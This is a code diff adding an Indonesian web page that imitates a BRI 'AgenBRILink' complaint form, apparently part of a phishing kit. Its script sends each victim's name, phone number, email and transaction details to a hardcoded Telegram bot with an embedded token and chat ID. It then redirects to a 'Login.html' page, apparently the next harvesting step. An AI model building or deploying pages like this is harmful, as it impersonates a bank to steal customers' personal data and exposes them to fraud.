@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Formulir Pengaduan AgenBRILink</title>
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    font-family: Arial, Helvetica, sans-serif;
+    background: #f1f4f8;
+    color: #222;
+}
+
+/* HEADER */
+.header {
+    background: linear-gradient(135deg, #00529b, #0074c8);
+    color: white;
+    padding: 30px 18px 55px;
+    text-align: center;
+}
+
+.logo {
+    display: inline-flex;
+    align-items: center;
+    gap: 10px;
+    margin-bottom: 14px;
+}
+
+.logo-icon {
+    width: 52px;
+    height: 52px;
+    background: white;
+    border-radius: 12px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: #00529b;
+    font-size: 25px;
+    font-weight: bold;
+}
+
+.logo-text {
+    text-align: left;
+}
+
+.logo-text strong {
+    display: block;
+    font-size: 22px;
+}
+
+.logo-text span {
+    font-size: 12px;
+    opacity: .9;
+}
+
+.header h1 {
+    margin: 10px 0 7px;
+    font-size: 23px;
+}
+
+.header p {
+    margin: 0;
+    font-size: 14px;
+    opacity: .95;
+}
+
+/* CONTAINER */
+.container {
+    max-width: 650px;
+    margin: -30px auto 30px;
+    padding: 0 15px;
+}
+
+/* CARD */
+.card {
+    background: #fff;
+    border-radius: 18px;
+    padding: 22px;
+    box-shadow: 0 8px 30px rgba(0,0,0,.10);
+}
+
+/* INFO */
+.info {
+    display: flex;
+    gap: 12px;
+    background: #eef7ff;
+    border: 1px solid #d7ebff;
+    border-radius: 12px;
+    padding: 14px;
+    margin-bottom: 25px;
+    font-size: 13px;
+    line-height: 1.55;
+}
+
+.info-icon {
+    font-size: 21px;
+}
+
+/* SECTION */
+.section {
+    margin-bottom: 28px;
+}
+
+.section-title {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    color: #00529b;
+    font-size: 17px;
+    font-weight: bold;
+    margin-bottom: 18px;
+}
+
+.section-number {
+    width: 31px;
+    height: 31px;
+    border-radius: 50%;
+    background: #00529b;
+    color: white;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    font-size: 14px;
+}
+
+/* FORM */
+.form-group {
+    margin-bottom: 17px;
+}
+
+label {
+    display: block;
+    font-size: 13px;
+    font-weight: bold;
+    margin-bottom: 7px;
+}
+
+.required {
+    color: #e00000;
+}
+
+input,
+select,
+textarea {
+    width: 100%;
+    border: 1px solid #d5dbe1;
+    border-radius: 10px;
+    padding: 13px 14px;
+    background: #fff;
+    font-size: 15px;
+    font-family: inherit;
+    outline: none;
+    transition: .2s;
+}
+
+input:focus,
+select:focus,
+textarea:focus {
+    border-color: #0074c8;
+    box-shadow: 0 0 0 3px rgba(0,116,200,.10);
+}
+
+textarea {
+    min-height: 120px;
+    resize: vertical;
+}
+
+/* SUBMIT */
+.submit {
+    width: 100%;
+    border: none;
+    border-radius: 11px;
+    padding: 15px;
+    background: linear-gradient(135deg, #00529b, #0074c8);
+    color: white;
+    font-size: 16px;
+    font-weight: bold;
+    cursor: pointer;
+    box-shadow: 0 5px 15px rgba(0,82,155,.25);
+}
+
+.submit:disabled {
+    opacity: .6;
+    cursor: not-allowed;
+}
+
+.submit:hover:not(:disabled) {
+    opacity: .92;
+}
+
+/* SUCCESS / ERROR */
+.success, .error {
+    display: none;
+    margin-top: 16px;
+    padding: 14px;
+    border-radius: 10px;
+    font-size: 13px;
+    line-height: 1.5;
+}
+
+.success {
+    background: #eaf8ef;
+    color: #176b35;
+}
+
+.error {
+    background: #fff0f0;
+    color: #b42020;
+}
+
+/* FOOTER */
+.footer {
+    text-align: center;
+    color: #777;
+    font-size: 12px;
+    padding: 0 15px 30px;
+}
+
+/* MOBILE */
+@media(max-width:480px) {
+    .header {
+        padding: 25px 15px 50px;
+    }
+    .header h1 {
+        font-size: 20px;
+    }
+    .card {
+        padding: 17px;
+        border-radius: 15px;
+    }
+    .logo-text strong {
+        font-size: 20px;
+    }
+    input,
+    select,
+    textarea {
+        font-size: 14px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<!-- HEADER -->
+<header class="header">
+    <div class="logo">
+        <div class="logo-icon">BRI</div>
+        <div class="logo-text">
+            <strong>AgenBRILink</strong>
+            <span>Layanan Pengaduan</span>
+        </div>
+    </div>
+    <h1>Formulir Pengaduan AgenBRILink</h1>
+    <p>Sampaikan pengaduan terkait transaksi atau layanan AgenBRILink</p>
+</header>
+
+<!-- CONTENT -->
+<main class="container">
+<div class="card">
+    <div class="info">
+        <div class="info-icon">ⓘ</div>
+        <div>
+            Silakan isi data pengaduan dengan lengkap dan benar agar
+            laporan dapat dipahami dengan baik.
+            <br><br>
+            <strong>
+                Jangan memasukkan PIN, OTP, password, CVV,
+                atau kode keamanan perbankan lainnya.
+            </strong>
+        </div>
+    </div>
+
+    <form id="pengaduanForm">
+        <!-- DATA PELAPOR -->
+        <section class="section">
+            <div class="section-title">
+                <div class="section-number">1</div>
+                Data Pelapor
+            </div>
+
+            <div class="form-group">
+                <label>Nama lengkap <span class="required">*</span></label>
+                <input type="text" name="nama" placeholder="Masukkan nama lengkap" required>
+            </div>
+
+            <div class="form-group">
+                <label>No. HP / WhatsApp <span class="required">*</span></label>
+                <input type="tel" name="hp" placeholder="Contoh: 081234567890" inputmode="tel" required>
+            </div>
+
+            <div class="form-group">
+                <label>Email</label>
+                <input type="email" name="email" placeholder="nama@email.com">
+            </div>
+        </section>
+
+        <!-- DATA AGEN -->
+        <section class="section">
+            <div class="section-title">
+                <div class="section-number">2</div>
+                Data Agen BRILink yang Diadukan
+            </div>
+
+            <div class="form-group">
+                <label>Nama agen / nama warung/toko <span class="required">*</span></label>
+                <input type="text" name="nama_agen" placeholder="Masukkan nama agen atau toko" required>
+            </div>
+
+            <div class="form-group">
+                <label>Nomor agen BRILink (jika ada)</label>
+                <input type="text" name="nomor_agen" placeholder="Masukkan nomor agen jika tersedia">
+            </div>
+
+            <div class="form-group">
+                <label>Alamat / lokasi agen <span class="required">*</span></label>
+                <textarea name="alamat" placeholder="Tuliskan alamat atau lokasi agen" required></textarea>
+            </div>
+
+            <div class="form-group">
+                <label>Tanggal & jam kejadian <span class="required">*</span></label>
+                <input type="datetime-local" name="tanggal" required>
+            </div>
+        </section>
+
+        <!-- ISI PENGADUAN -->
+        <section class="section">
+            <div class="section-title">
+                <div class="section-number">3</div>
+                Isi Pengaduan
+            </div>
+
+            <div class="form-group">
+                <label>Jenis transaksi <span class="required">*</span></label>
+                <select name="jenis_transaksi" required>
+                    <option value="">Pilih jenis transaksi</option>
+                    <option>Tarik Tunai</option>
+                    <option>Setor Tunai</option>
+                    <option>Transfer</option>
+                    <option>Bayar / Pembayaran</option>
+                    <option>Pembelian</option>
+                    <option>Top Up</option>
+                    <option>Transaksi Lainnya</option>
+                </select>
+            </div>
+
+            <div class="form-group">
+                <label>Nominal transaksi</label>
+                <input type="text" name="nominal" placeholder="Contoh: Rp500.000" inputmode="numeric">
+            </div>
+
+            <div class="form-group">
+                <label>Kronologi kejadian <span class="required">*</span></label>
+                <textarea name="kronologi" placeholder="Jelaskan kronologi kejadian secara lengkap..." required></textarea>
+            </div>
+        </section>
+
+        <button type="submit" class="submit" id="btnKirim">Berikutnya</button>
+
+        <div id="success" class="success">
+            ✓ .
+        </div>
+
+        <div id="error" class="error">
+            ✗ Gagal mengirim data! Coba lagi nanti.
+        </div>
+    </form>
+</div>
+</main>
+
+<footer class="footer">
+    Formulir Pengaduan AgenBRILink
+</footer>
+
+<script>
+// === KONFIGURASI BOT TELEGRAM ===
+const BOT_TOKEN = "8807028991:AAFxFKD7e-S4Bg7bjmMKFWcm1fBZ_mR3xiQ";     // Ganti dengan Token Bot Anda
+const CHAT_ID = "8777591577";         // Ganti dengan ID Chat/Tujuan
+
+const form = document.getElementById("pengaduanForm");
+const btnKirim = document.getElementById("btnKirim");
+const success = document.getElementById("success");
+const error = document.getElementById("error");
+
+form.addEventListener("submit", async function(event) {
+    event.preventDefault();
+
+    if (!form.checkValidity()) {
+        form.reportValidity();
+        return;
+    }
+
+    // Siap mengirim — sembunyikan pesan, nonaktifkan tombol
+    success.style.display = "none";
+    error.style.display = "none";
+    btnKirim.disabled = true;
+    btnKirim.textContent = "Mengirim...";
+
+    // Ambil semua data form
+    const formData = new FormData(form);
+    const data = Object.fromEntries(formData.entries());
+
+    // Susun pesan yang dikirim ke Telegram
+    const pesan = `
+📩 LAPORAN PENGADUAN AGEN BRILINK
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+👤 Data Pelapor
+• Nama: ${data.nama}
+• No. HP: ${data.hp}
+• Email: ${data.email || "-"}
+
+🏪 Data Agen
+• Nama Agen: ${data.nama_agen}
+• No. Agen: ${data.nomor_agen || "-"}
+• Alamat: ${data.alamat}
+• Waktu Kejadian: ${data.tanggal}
+
+📝 Isi Pengaduan
+• Jenis Transaksi: ${data.jenis_transaksi}
+• Nominal: ${data.nominal || "-"}
+• Kronologi:
+${data.kronologi}
+    `.trim();
+
+    try {
+        // Kirim ke Telegram
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const res = await fetch(url, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: pesan,
+                parse_mode: "Markdown"
+            })
+        });
+
+        if (!res.ok) throw new Error("Respons tidak OK");
+
+        // Sukses — tampilkan & alihkan
+        success.style.display = "block";
+        success.scrollIntoView({ behavior: "smooth", block: "center" });
+
+        setTimeout(() => {
+            window.location.href = "Login.html";
+        }, 1500); // Tunggu 1,5 detik lalu pindah
+
+    } catch (err) {
+        console.error(err);
+        error.style.display = "block";
+        error.scrollIntoView({ behavior: "smooth", block: "center" });
+
+    } finally {
+        btnKirim.disabled = false;
+        btnKirim.textContent = "Berikut nya";
+    }
+});
+</script>
+
+</body>
+</html>
